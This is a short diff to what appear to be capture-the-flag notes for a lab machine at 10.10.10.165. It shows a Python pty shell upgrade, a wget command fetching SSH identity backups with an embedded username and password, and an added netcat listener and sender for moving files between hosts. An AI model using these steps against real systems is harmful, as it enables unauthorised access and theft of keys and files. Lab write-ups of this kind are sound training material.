@@ -29,4 +29,8 @@ pty.spawn("/bin/bash")
 wget http://david:Nowonly4me@10.10.10.165/~david/protected-file-area/backup-ssh-identity-files.tgz
 nc won't need Nowonly4me
 ```
-
+```
+# On the receiving end running,
+nc -l -p 1234 > out.file
+# On the sending end running,
+nc -w 3 <IP> 1234 < out.file
